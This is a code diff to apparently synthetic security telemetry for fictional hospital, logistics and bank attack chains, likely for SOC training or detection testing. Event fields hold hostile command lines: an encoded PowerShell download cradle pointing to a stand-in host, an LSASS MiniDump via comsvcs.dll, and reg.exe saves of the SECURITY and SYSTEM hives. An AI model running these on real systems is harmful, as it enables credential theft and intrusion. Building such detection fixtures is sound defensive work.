@@ -3612,7 +3612,7 @@ const MEDCORE_ATTACKS: TelemetryEvent[] = [
     severity: "medium", vendor: "SentinelOne", hostname: "WS-MED-PETERS", user_email: "dr.peters@medcorehealth.org", src_ip: "192.168.10.78",
     description: "Opening a Word document on WS-MED-PETERS triggered a hidden command line and then a hidden PowerShell command",
     mitre_technique: "T1059.001",
-    process: { name: "powershell.exe", pid: 4422, parent_name: "cmd.exe", parent_pid: 4421, user: "dr.peters", cmdline: "powershell.exe -WindowStyle Hidden -EncodedCommand JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGMALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQBtAGUAZAB1AHAAZABhAHQAZQAuAG4AZQB0AC8AbQAuAHAAcwAxACcAKQA=", hash: { sha256: "f10052e10c319749ccd6aead272df3e831e4d4224a32ac589e1a577db38e2b70" } },
+    process: { name: "powershell.exe", pid: 4422, parent_name: "cmd.exe", parent_pid: 4421, user: "dr.peters", integrity: "high", cmdline: "powershell.exe -WindowStyle Hidden -EncodedCommand JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGMALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQBtAGUAZAB1AHAAZABhAHQAZQAuAG4AZQB0AC8AbQAuAHAAcwAxACcAKQA=", hash: { sha256: "f10052e10c319749ccd6aead272df3e831e4d4224a32ac589e1a577db38e2b70" } },
     file: { path: "C:\\Users\\dr.peters\\AppData\\Local\\Temp\\Melding_2026_05.docm", sha256: "f10052e10c319749ccd6aead272df3e831e4d4224a32ac589e1a577db38e2b70" },
     raw: { "s1.indicator.name": "OFFICE_MACRO_CMD_SPAWN", "action_result": "allowed" }
   },
@@ -3625,6 +3625,41 @@ const MEDCORE_ATTACKS: TelemetryEvent[] = [
     description: "WS-MED-PETERS queried cdn-medupdate.net and received 198.51.100.214",
     mitre_technique: "T1071.001",
     raw: { "dns.question.name": "cdn-medupdate.net", "dns.question.type": "A", "dns.response_code": "NOERROR", "dns.answers.data": "198.51.100.214", "dns.answers.ttl": "300", "action_result": "allowed" }
+  },
+  {
+    // The way to the EMR server: k.devries (IT) had signed in to this desktop for a support call, so the
+    // payload dumps LSASS for the cached admin credential. Dumping LSASS needs an elevated token: clinical
+    // desktops give the signed-in clinician local admin with UAC off for the legacy EMR client, so the
+    // macro's PowerShell already runs High (mc_a2). S1's policy is Protect for malicious and Detect for
+    // suspicious threats, so this one is flagged and not stopped, while the ransomware (mc_a4) is killed.
+    id: "mc_a3b", ts: "2026-05-10T08:27:00.000Z", source: "edr", event_type: "process_access",
+    severity: "high", vendor: "SentinelOne", hostname: "WS-MED-PETERS", user_email: "dr.peters@medcorehealth.org", src_ip: "192.168.10.78",
+    is_detection: true,
+    description: "rundll32.exe started by the hidden PowerShell on WS-MED-PETERS wrote a memory dump of lsass.exe with comsvcs.dll MiniDump",
+    mitre_technique: "T1003.001",
+    process: { name: "rundll32.exe", pid: 4517, parent_name: "powershell.exe", parent_pid: 4422, user: "dr.peters", integrity: "high",
+               path: "C:\\Windows\\System32\\rundll32.exe", cmdline: "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\Users\\Public\\wer8812.dmp full" },
+    file: { path: "C:\\Users\\Public\\wer8812.dmp", name: "wer8812.dmp" },
+    raw: { "s1.eventType": "Indicators", "s1.indicator.name": "LSASS_MEMORY_READ", "s1.tgtProcName": "lsass.exe", "s1.granted_access": "0x1FFFFF", "s1.mitigation_status": "not_mitigated", "s1.threat.mitigationStatus": "not_mitigated", "s1.threat.confidenceLevel": "suspicious", "s1.detection.classification": "Suspicious Activity", "action_result": "allowed" }
+  },
+  {
+    // The stolen credential is used from the phished desktop: PsExec's network logon with NTLM to the EMR
+    // server, seconds before it installs its service there (mc_a3d).
+    id: "mc_a3c", ts: "2026-05-10T08:46:57.000Z", source: "ad", event_type: "auth_success",
+    severity: "medium", vendor: "Windows Security", user_email: "k.devries@medcorehealth.org", src_ip: "192.168.10.78",
+    hostname: "SRV-MEDCORE-EMR01",
+    description: "k.devries signed in over the network to SRV-MEDCORE-EMR01 from WS-MED-PETERS (192.168.10.78) with NTLM",
+    mitre_technique: "T1550.002",
+    raw: { "winlog.event_id": "4624", "winlog.event_data.LogonType": "3", "winlog.event_data.AuthenticationPackageName": "NTLM", "winlog.event_data.LmPackageName": "NTLM V2", "winlog.event_data.LogonProcessName": "NtLmSsp ", "winlog.event_data.TargetUserName": "k.devries", "winlog.event_data.TargetDomainName": "MEDCORE", "winlog.event_data.TargetLogonId": "0x7A21F3", "winlog.event_data.WorkstationName": "WS-MED-PETERS", "winlog.event_data.IpAddress": "192.168.10.78", "winlog.event_data.IpPort": "51644", "action_result": "allowed" }
+  },
+  {
+    // PsExec installs its service on the target before it runs anything there.
+    id: "mc_a3d", ts: "2026-05-10T08:47:00.000Z", source: "ad", event_type: "service_install",
+    severity: "high", vendor: "Windows Security", user_email: "k.devries@medcorehealth.org", src_ip: "192.168.10.200",
+    hostname: "SRV-MEDCORE-EMR01",
+    description: "The PSEXESVC service was installed on SRV-MEDCORE-EMR01 under the network session k.devries opened from WS-MED-PETERS",
+    mitre_technique: "T1569.002",
+    raw: { "winlog.channel": "System", "winlog.provider_name": "Service Control Manager", "winlog.event_id": "7045", "winlog.event_data.ServiceName": "PSEXESVC", "winlog.event_data.ImagePath": "%SystemRoot%\\PSEXESVC.exe", "winlog.event_data.ServiceType": "user mode service", "winlog.event_data.StartType": "demand start", "winlog.event_data.AccountName": "LocalSystem", "action_result": "allowed" }
   },
   {
     id: "mc_a4", ts: "2026-05-10T08:49:00.000Z", source: "edr", event_type: "av_detection",
@@ -4140,11 +4175,34 @@ const GLOBALLOGIS_ATTACKS: TelemetryEvent[] = [
     raw: { "sophos.event_type": "Malware", "sophos.detection_name": "PUA.Tool.Mimikatz", "sophos.action": "quarantine", "action_result": "quarantined", "quarantine.status": "quarantined" }
   },
   {
+    // Mimikatz was quarantined, so the hash comes another way: the WMS scanner service on this terminal runs
+    // as svc-wms, and its password sits in the LSA secrets of the SECURITY hive. reg.exe is not blocked.
+    id: "gl_b1b", ts: "2026-05-10T07:46:00.000Z", source: "sysmon", event_type: "process_create",
+    severity: "high", vendor: "Microsoft Sysmon", hostname: "WH-TERM-012", src_ip: "10.50.10.12",
+    description: "From the same console, reg.exe on WH-TERM-012 saved the SECURITY hive, where the svc-wms service password is kept as an LSA secret, to C:\\Temp",
+    mitre_technique: "T1003.004",
+    process: { name: "reg.exe", pid: 7134, parent_name: "cmd.exe", parent_pid: 7099, user: "Administrator", integrity: "high",
+               path: "C:\\Windows\\System32\\reg.exe", cmdline: "reg.exe save HKLM\\SECURITY C:\\Temp\\sec.hiv /y" },
+    file: { path: "C:\\Temp\\sec.hiv", name: "sec.hiv" },
+    raw: { "winlog.event_id": "1", "winlog.event_data.IntegrityLevel": "High", "action_result": "allowed" }
+  },
+  {
+    // The LSA secrets are encrypted with the boot key, which lives in the SYSTEM hive: both are needed offline.
+    id: "gl_b1c", ts: "2026-05-10T07:46:09.000Z", source: "sysmon", event_type: "process_create",
+    severity: "high", vendor: "Microsoft Sysmon", hostname: "WH-TERM-012", src_ip: "10.50.10.12",
+    description: "Nine seconds later reg.exe on WH-TERM-012 saved the SYSTEM hive, which holds the boot key that decrypts the LSA secrets, to C:\\Temp",
+    mitre_technique: "T1003.004",
+    process: { name: "reg.exe", pid: 7141, parent_name: "cmd.exe", parent_pid: 7099, user: "Administrator", integrity: "high",
+               path: "C:\\Windows\\System32\\reg.exe", cmdline: "reg.exe save HKLM\\SYSTEM C:\\Temp\\sys.hiv /y" },
+    file: { path: "C:\\Temp\\sys.hiv", name: "sys.hiv" },
+    raw: { "winlog.event_id": "1", "winlog.event_data.IntegrityLevel": "High", "action_result": "allowed" }
+  },
+  {
     id: "gl_b2", ts: "2026-05-10T07:55:00.000Z", source: "ad", event_type: "auth_success",
     severity: "medium", vendor: "Windows Security", user_email: "svc-wms@globallogis.de", src_ip: "10.50.10.12",
     hostname: "SRV-GL-WMS01",
     description: "The svc-wms service account logged in to SRV-GL-WMS01 from warehouse terminal WH-TERM-012",
-    mitre_technique: "T1550.002",
+    mitre_technique: "T1078.002",
     raw: { "winlog.event_id": "4624", "winlog.event_data.LogonType": "3", "winlog.event_data.AuthenticationPackageName": "NTLM", "winlog.event_data.WorkstationName": "WH-TERM-012", "action_result": "allowed" }
   },
   {
@@ -4257,18 +4315,14 @@ const GLOBALLOGIS_ATTACKS: TelemetryEvent[] = [
 // Chain C: Rogue trading - market manipulation via authorized account
 const QUANTUMBANK_ATTACKS: TelemetryEvent[] = [
   // ── Chain A ──────────────────────────────────────────────────────────────
+  // One intrusion: a mail attachment starts a beacon on m.huber's workstation, the beacon's C2 is only
+  // alerted on (not blocked), the operator captures m.huber's Okta password, then pushes MFA from Moldova
+  // until it is approved and takes a CoreBanking token.
   {
-    id: "qb_a1", ts: "2026-05-10T08:55:00.000Z", source: "okta", event_type: "mfa_challenge",
-    severity: "medium", vendor: "Okta", user_email: "m.huber@quantumbank.ch", src_ip: "198.51.100.197",
-    description: "m.huber - 14 MFA pushes from Moldova, approved on #14 (MFA fatigue)",
-    mitre_technique: "T1621",
-    raw: { "okta.eventType": "user.authentication.auth_via_mfa", "okta.debugContext.debugData.factor": "OKTA_VERIFY_PUSH", "okta.debugContext.debugData.riskLevel": "CRITICAL", "okta.outcome.result": "SUCCESS", "okta.client.ipAddress": "198.51.100.197", "okta.client.geographicalContext.country": "Moldova", "action_result": "allowed" }
-  },
-  {
-    id: "qb_a2", ts: "2026-05-10T09:02:00.000Z", is_detection: true, source: "edr", event_type: "process_create",
+    id: "qb_a1", ts: "2026-05-10T08:31:00.000Z", is_detection: true, source: "edr", event_type: "process_create",
     severity: "medium", vendor: "CrowdStrike Falcon", hostname: "WKS-QB-012", user_email: "m.huber@quantumbank.ch", src_ip: "10.100.1.12",
     description: "OUTLOOK.EXE on WKS-QB-012 spawned a process masquerading as svchost.exe from a user-writable temp folder, and CrowdStrike raised a detection on it",
-    mitre_technique: "T1055.001",
+    mitre_technique: "T1036.005",
     process: { name: "svchost.exe", pid: 9912, parent_name: "OUTLOOK.EXE", parent_pid: 3200, user: "m.huber",
                path: "C:\\Users\\m.huber\\AppData\\Local\\Temp\\svchost.exe",
                cmdline: "C:\\Users\\m.huber\\AppData\\Local\\Temp\\svchost.exe -k netsvcs",
@@ -4276,11 +4330,19 @@ const QUANTUMBANK_ATTACKS: TelemetryEvent[] = [
     raw: { "crowdstrike.event_simpleName": "DetectionSummaryEvent", "threat.name": "CobaltStrike.beacon.v4", "crowdstrike.CommandLine": "C:\\Users\\m.huber\\AppData\\Local\\Temp\\svchost.exe -k netsvcs", "crowdstrike.FileName": "svchost.exe", "crowdstrike.FilePath": "C:\\Users\\m.huber\\AppData\\Local\\Temp\\", "crowdstrike.ParentBaseFileName": "OUTLOOK.EXE", "crowdstrike.UserName": "m.huber", "crowdstrike.SHA256HashData": "dfcfb9d9e92004fe8ed31789a3791a8f57ee892b55245360e00da328e1ccb0bd", "action_result": "allowed", "crowdstrike.SeverityName": "MEDIUM" }
   },
   {
-    id: "qb_a3", ts: "2026-05-10T09:05:00.000Z", source: "firewall", event_type: "net_connection",
+    // The workstation segment's threat profile is set to alert, so the C2 session is logged and goes through.
+    id: "qb_a2", ts: "2026-05-10T08:34:00.000Z", source: "firewall", event_type: "net_connection",
     severity: "high", vendor: "Palo Alto Networks PAN-OS", src_ip: "10.100.1.12", dst_ip: "198.51.100.199", dst_port: 443,
-    description: "Palo Alto blocked an outbound HTTPS connection from WKS-QB-012 to 198.51.100.199 on threat signature 94201",
+    description: "Palo Alto logged threat signature 94201 on an outbound HTTPS session from WKS-QB-012 to 198.51.100.199 and allowed it (alert-only profile)",
     mitre_technique: "T1071.001",
-    raw: { "pan.action": "block", "pan.threat_name": "Cobalt-Strike-C2-Malleable-Profile", "pan.threat_id": "94201", "pan.threat_severity": "critical", "action_result": "blocked" }
+    raw: { "pan.action": "alert", "pan.threat_name": "Cobalt-Strike-C2-Malleable-Profile", "pan.threat_id": "94201", "pan.threat_severity": "critical", "action_result": "allowed" }
+  },
+  {
+    id: "qb_a3", ts: "2026-05-10T08:55:00.000Z", source: "okta", event_type: "mfa_challenge",
+    severity: "medium", vendor: "Okta", user_email: "m.huber@quantumbank.ch", src_ip: "198.51.100.197",
+    description: "m.huber's correct password was entered from Moldova, then 14 Okta Verify pushes were sent until #14 was approved (MFA fatigue)",
+    mitre_technique: "T1621",
+    raw: { "okta.eventType": "user.authentication.auth_via_mfa", "okta.debugContext.debugData.factor": "OKTA_VERIFY_PUSH", "okta.debugContext.debugData.riskLevel": "CRITICAL", "okta.outcome.result": "SUCCESS", "okta.client.ipAddress": "198.51.100.197", "okta.client.geographicalContext.country": "Moldova", "okta.authenticationContext.externalSessionId": "102aK7pQzX2mNvBc9wRt4Yz1D", "action_result": "allowed" }
   },
   {
     id: "qb_a4", ts: "2026-05-10T09:15:00.000Z", source: "okta", event_type: "auth_success",
@@ -4300,9 +4362,9 @@ const QUANTUMBANK_ATTACKS: TelemetryEvent[] = [
   {
     id: "qb_b2", ts: "2026-05-10T11:08:00.000Z", source: "cloudtrail", event_type: "cloud_api_call",
     severity: "medium", vendor: "AWS CloudTrail", user_email: "l.brunner@quantumbank.ch", src_ip: "10.100.1.20",
-    description: "l.brunner disabled encryption on the qb-trades-db01 database - no change ticket on file",
-    mitre_technique: "T1565.001",
-    raw: { "aws.cloudtrail.eventName": "ModifyDBInstance", "aws.cloudtrail.request_parameters.db_instance_id": "qb-trades-db01", "aws.cloudtrail.request_parameters.storage_encrypted": "false", "aws.cloudtrail.awsRegion": "eu-central-2", "action_result": "allowed" }
+    description: "l.brunner turned off deletion protection and automated backups on the qb-trades-db01 database - no change ticket on file",
+    mitre_technique: "T1490",
+    raw: { "aws.cloudtrail.eventName": "ModifyDBInstance", "aws.cloudtrail.eventSource": "rds.amazonaws.com", "aws.cloudtrail.request_parameters.dBInstanceIdentifier": "qb-trades-db01", "aws.cloudtrail.request_parameters.deletionProtection": "false", "aws.cloudtrail.request_parameters.backupRetentionPeriod": "0", "aws.cloudtrail.request_parameters.applyImmediately": "true", "aws.cloudtrail.awsRegion": "eu-central-2", "action_result": "allowed" }
   },
   {
     id: "qb_b3", ts: "2026-05-10T11:20:00.000Z", source: "proxy", event_type: "http_request",
@@ -4310,6 +4372,22 @@ const QUANTUMBANK_ATTACKS: TelemetryEvent[] = [
     description: "l.brunner attempted upload of trading-positions-may2026.pdf to transfer.sh - blocked by DLP, confidential financial data violation",
     mitre_technique: "T1567",
     raw: { "zscaler.action": "Blocked", "zscaler.dlp_scan": "confidential_financial_data", "zscaler.filename": "trading-positions-may2026.pdf", "zscaler.dlp_dict_matches": "Confidential - Financial Records / Trading Positions (312 matches)", "action_result": "blocked" }
+  },
+  {
+    // The session the log clearing runs in: l.brunner opens RDP to the admin server through the CyberArk PSM.
+    id: "qb_b3b", ts: "2026-05-10T11:27:00.000Z", source: "iam", event_type: "auth_success",
+    severity: "medium", vendor: "CyberArk PAM", user_email: "l.brunner@quantumbank.ch", src_ip: "10.100.1.20",
+    description: "l.brunner opened an RDP session to SRV-QB-ADMIN01 through the CyberArk PSM with his own account (ad hoc connection), no change ticket",
+    mitre_technique: "T1021.001",
+    raw: { "act": "PSM Connect", "cs2": "PSM-AdHoc", "duser": "l.brunner", "dhost": "SRV-QB-ADMIN01", "app": "PSM-RDP", "action_result": "allowed" }
+  },
+  {
+    id: "qb_b3c", ts: "2026-05-10T11:27:20.000Z", source: "edr", event_type: "auth_success",
+    authentication: { method: "Kerberos", result: "success", logon_type: 10 },
+    severity: "low", vendor: "CrowdStrike Falcon", hostname: "SRV-QB-ADMIN01", user_email: "l.brunner@quantumbank.ch", src_ip: "10.100.1.10",
+    description: "Falcon recorded a RemoteInteractive logon on SRV-QB-ADMIN01 from the PSM server for the session l.brunner opened",
+    mitre_technique: "T1021.001",
+    raw: { "crowdstrike.event_simpleName": "UserLogon", "crowdstrike.LogonType": "10", "crowdstrike.UserName": "l.brunner", "crowdstrike.ComputerName": "SRV-QB-ADMIN01", "crowdstrike.RemoteAddressIP4": "10.100.0.45", "action_result": "allowed" }
   },
   {
     id: "qb_b4", ts: "2026-05-10T11:32:00.000Z", is_detection: true, source: "edr", event_type: "process_create",
